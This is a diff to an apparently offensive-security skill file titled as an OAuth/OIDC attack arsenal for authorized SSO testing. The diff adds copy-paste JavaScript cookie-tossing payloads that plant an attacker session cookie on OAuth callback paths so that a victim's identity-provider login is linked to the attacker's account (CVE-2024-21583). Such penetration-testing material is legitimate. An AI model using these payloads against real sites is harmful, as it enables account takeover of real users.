@@ -1,6 +1,6 @@
 # OAuth 2.0 / OIDC Attack Arsenal — `godmode-oauth`
 
-Exhaustive, copy-paste probe/attack set for authorized SSO testing. `SKILL.md` carries the curated subset and methodology. Account-takeover PoCs use two test accounts you control — never a real user. `oast` = your collaborator host; `client.example.com` = the registered client; `/callback` = its registered redirect.
+Copy-paste probe/attack set for authorized SSO testing. `SKILL.md` carries the curated subset and methodology. Account-takeover PoCs use two test accounts you control — never a real user. `oast` = your collaborator host; `client.example.com` = the registered client; `/callback` = its registered redirect.
 
 ---
 
@@ -109,9 +109,14 @@ at_hash / c_hash — access-token/code binding validated?
 ## 7. Cookie-tossing / session-fixation against the OAuth flow
 
 ```text
-# Set/overwrite the client's pre-auth state or session cookie from a sibling subdomain so the
-#   attacker's flow state is used in the victim's browser (Snyk 2024: OAuth hijack via cookie tossing;
-#   GitPod fix used __Host- prefix, CVE-2024-21583). See godmode-session-attacks.
+# Needs JS or cookie-setting control on any subdomain (XSS, user-hosted workspace/pages).
+# From that subdomain, toss YOUR session cookie onto the parent domain with a more specific Path so
+#   the browser sends it first on the OAuth endpoints only (Snyk, Elliot Ward, 2024-11-26):
+document.cookie="<session_cookie>=<ATTACKER_SESSION>; Domain=.target.com; Path=/auth/<idp>/callback; Secure"
+document.cookie="<session_cookie>=<ATTACKER_SESSION>; Domain=.target.com; Path=/api/authorize; Secure"
+# Victim stays logged in elsewhere, but their "Connect <IdP>" completes under your session ->
+#   their provider identity is linked to YOUR account (GitPod, CVE-2024-21583). Fix: __Host- cookies.
+# Prove with two test accounts. See godmode-session-attacks for cookie-prefix and tossing details.
 ```
 
 ## 8. Scope / consent abuse
